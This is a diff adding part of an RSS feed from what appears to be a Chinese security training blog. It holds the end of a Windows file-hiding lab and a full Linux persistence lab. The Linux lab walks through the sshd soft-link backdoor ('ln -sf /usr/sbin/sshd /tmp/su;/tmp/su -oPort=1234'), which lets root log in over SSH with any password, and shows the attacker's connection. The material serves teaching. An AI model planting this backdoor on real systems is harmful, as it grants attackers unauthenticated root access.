+             alt="Windows 权限维持实验：（1） 切换回administrator管理员用户，对C盘的test.exe文件进行操作…"
+             
+             loading="lazy" decoding="async" width="1332" height="538"/>
+    </a>
+</div>
+</p>
+<h4 id="2-输入cmd后敲回车键在命令窗口执行命令attrib-testtxt-s-h可发现testtxt文件将被隐藏如图所示">（2） 输入cmd后敲回车键，在命令窗口执行命令attrib test.txt +s +h，可发现test.txt文件将被隐藏，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2250ec99d4ba.webp">
+        <img src="/images/security/sec-2250ec99d4ba.webp"
+             alt="Windows 权限维持实验：（2） 输入cmd后敲回车键，在命令窗口执行命令attrib test.txt &#43;s &#43;…"
+             
+             loading="lazy" decoding="async" width="751" height="493"/>
+    </a>
+</div>
+</p>
+<h4 id="3-取消testtxt隐藏执行命令attrib-testtxt--s--h-r进行取消隐藏如图所示">（3） 取消test.txt隐藏。执行命令attrib test.txt -s -h –r，进行取消隐藏，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c3119baf801f.webp">
+        <img src="/images/security/sec-c3119baf801f.webp"
+             alt="Windows 权限维持实验：（3） 取消test.txt隐藏。执行命令attrib test.txt -s -h –…"
+             
+             loading="lazy" decoding="async" width="892" height="507"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Linux 权限维持（实训）</title>
+      <link>https://yuexuan521.github.io/zh/posts/linux%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+      <pubDate>Sun, 11 Jan 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/linux%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</guid>
+      <description>通过建立软链接方式，实现使用root身份任意密码ssh连接目标主机。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过建立软链接方式，实现使用root身份任意密码ssh连接目标主机。</p>
+<h2 id="知识点">【知识点】</h2><p>sshd软链接、pam_rootok.so模块。</p>
+<h2 id="实验原理">【实验原理】</h2><p>sshd软链接是linux下很经典的一种权限维持方法，其中涉及了一个比较重要的模块pam_rootok.so模块，此模块的功能是：如果用户的UID是0，则返回成功，当/etc/pam.d/ssh文件配置了suth sufficient pam_rootok.so时可以不需要密码登录。
+当在目标主机执行ln -sf /usr/sbin/sshd /tmp/su;/tmp/su -oPort=1234命令，建立sshd的软链接后门，PAM认证时会根据软链接的名字到/etc/pam.d目录中寻找对应到PAM认证的文件。由于软链接到文件su，所以ssh的认证文件就被替换成了/etc/pam.s/su，而su文件中默认配置了suth sufficient pam_rootok.so，从而导致ssh可以不需要密码登录。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>网络设备：交换机*1</li>
+<li>主机终端： kali2020主机<em>1台、CentOS7主机</em>1台</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4e4f4785d360.webp">
+        <img src="/images/security/sec-4e4f4785d360.webp"
+             alt="Linux 权限维持（实训）：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="651" height="184"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>为目标主机创建软链接。</li>
+<li>攻击端ssh连接目标主机。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-创建目标主机sshd软链接后门此为获取目标主机权限后通过远程等方式操作目标主机的步骤">1. 创建目标主机sshd软链接后门（此为获取目标主机权限后，通过远程等方式操作目标主机的步骤）</h3><h4 id="1-登录拓扑图右侧的目标主机用户名密码root-com1234-通常ssh服务默认使用pam进行身份验证执行命令cat-etcsshsshd_config--grep-usepam查看etcsshsshd_config是否开启pam认证如图所示处于开启状态">（1） 登录拓扑图右侧的目标主机，用户名/密码：root /com.1234 。通常ssh服务默认使用PAM进行身份验证，执行命令cat /etc/ssh/sshd_config | grep UsePAM，查看/etc/ssh/sshd_config是否开启PAM认证，如图所示，处于开启状态。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7940a450b745.webp">
+        <img src="/images/security/sec-7940a450b745.webp"
+             alt="Linux 权限维持（实训）：（1） 登录拓扑图右侧的目标主机，用户名/密码：root /com.1234 。通常ss…"
+             
+             loading="lazy" decoding="async" width="1260" height="88"/>
+    </a>
+</div>
+</p>
+<h4 id="2-执行命令mkdir-runsshd创建目录执行命令ln--sf-usrsbinsshd-tmpsutmpsu--oport1234建立sshd的软链接后门运行成功后便可以用root身份使用任意密码进行登录如图所示">（2） 执行命令mkdir /run/sshd，创建目录。执行命令ln -sf /usr/sbin/sshd /tmp/su;/tmp/su -oPort=1234，建立sshd的软链接后门，运行成功后便可以用root身份使用任意密码进行登录，如图所示。</h4><blockquote>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ln -sf /usr/sbin/sshd /tmp/su;/tmp/su -oPort=1234
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>这条命令包含两个主要部分，它们通过分号<code>;</code>连接在一起，表示在shell中顺序执行这两个命令。我们逐个解析：</p>
+<h3 id="第一部分ln--sf-usrsbinsshd-tmpsu">第一部分：<code>ln -sf /usr/sbin/sshd /tmp/su</code></h3><ul>
+<li><strong><code>ln</code></strong>：这是“link”的缩写，用于创建链接。在这个命令中，<code>ln</code>用于创建硬链接或符号链接，具体取决于提供的选项。</li>
+<li><strong><code>-s</code></strong>：这个选项指示<code>ln</code>创建一个符号链接（也称为软链接），而不是硬链接。符号链接类似于Windows系统中的快捷方式，它包含指向另一个文件或目录的引用。</li>
+<li><strong><code>-f</code></strong>：这个选项是“force”的缩写，用于强制覆盖已存在的目标链接，如果没有这个选项，<code>ln</code>会在目标链接已存在时停止并报错。</li>
+<li><strong><code>/usr/sbin/sshd</code></strong>：这是原始文件的路径，也就是链接指向的目标。<code>sshd</code>是SSH守护进程的可执行文件，通常用于接受SSH连接。</li>
+<li><strong><code>/tmp/su</code></strong>：这是新创建的符号链接的路径。在这个例子中，<code>su</code>将作为一个指向<code>sshd</code>的符号链接存在于<code>/tmp</code>目录下。</li>
+</ul>
+<h3 id="第二部分tmpsu--oport1234">第二部分：<code>/tmp/su -oPort=1234</code></h3><ul>
+<li><strong><code>/tmp/su</code></strong>：这是第一部分中创建的符号链接，现在它将被当作一个可执行文件运行。</li>
+<li><strong><code>-oPort=1234</code></strong>：这是<code>sshd</code>守护进程的启动选项。<code>-o</code>选项用于指定配置选项，<code>Port=1234</code>指示<code>sshd</code>在非标准端口1234上监听SSH连接。默认情况下，<code>sshd</code>通常在端口22上监听。</li>
+</ul>
+</blockquote>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d558c33caa9b.webp">
+        <img src="/images/security/sec-d558c33caa9b.webp"
+             alt="Linux 权限维持（实训）：（2） 执行命令mkdir /run/sshd，创建目录。执行命令ln -sf /usr…"
+             
+             loading="lazy" decoding="async" width="1005" height="64"/>
+    </a>
+</div>
+</p>
+<h3 id="2-登录攻击端进行ssh连接目标主机">2. 登录攻击端，进行ssh连接目标主机</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码rootcom1234-右击桌面空白处选择open-terminal-here选项打开终端如图所示执行命令ssh---p-1234输入指令yes确认进行连接待系统提示输入密码时输入任意字符按下回车键即可执行命令ifconfig验证ip如图所示ip地址为目标主机的ip地址19216812使用root用户ssh连接目标主机成功">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234 。右击桌面空白处，选择Open Terminal Here选项，打开终端，如图所示。执行命令ssh <a href="mailto:root@192.168.1.2">root@192.168.1.2</a> -p 1234，输入指令yes，确认进行连接，待系统提示输入密码时输入任意字符按下回车键即可。执行命令ifconfig，验证ip，如图所示，IP地址为目标主机的IP地址192.168.1.2。使用root用户ssh连接目标主机成功。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Linux 权限维持（实训）：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234 。右击桌面…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4cba77472162.webp">
+        <img src="/images/security/sec-4cba77472162.webp"
+             alt="Linux 权限维持（实训）：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234 。右击桌面…"
+             
+             loading="lazy" decoding="async" width="1236" height="772"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
